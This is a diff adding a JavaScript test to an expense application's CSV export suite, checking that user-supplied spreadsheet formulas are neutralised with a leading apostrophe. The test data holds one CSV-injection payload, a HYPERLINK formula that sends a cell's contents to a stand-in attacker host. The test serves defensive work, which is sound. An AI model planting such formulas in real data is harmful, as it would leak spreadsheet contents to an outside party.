@@ -102,4 +102,26 @@ describe("CSV exports", () => {
     expect(body).toContain("Dépense du jour");
     expect(body).not.toContain("Ancienne dépense");
   });
+
+  it("neutralises spreadsheet formulas coming from user input (CSV injection)", async () => {
+    const { token } = await createEmployee("ADMIN");
+    await request(app)
+      .post("/api/expenses")
+      .set("Authorization", `Bearer ${token}`)
+      .send({
+        label: '=HYPERLINK("http://attaquant/?x="&A1,"Facture")',
+        category: "Autre",
+        amount: 100,
+      });
+
+    const res = await request(app)
+      .get("/api/expenses/export")
+      .set("Authorization", `Bearer ${token}`);
+
+    const body = res.text.slice(1);
+    // The leading apostrophe is what makes Excel/LibreOffice treat the cell
+    // as text instead of executing it.
+    expect(body).toContain("'=HYPERLINK");
+    expect(body).not.toMatch(/,=HYPERLINK/);
+  });
 });
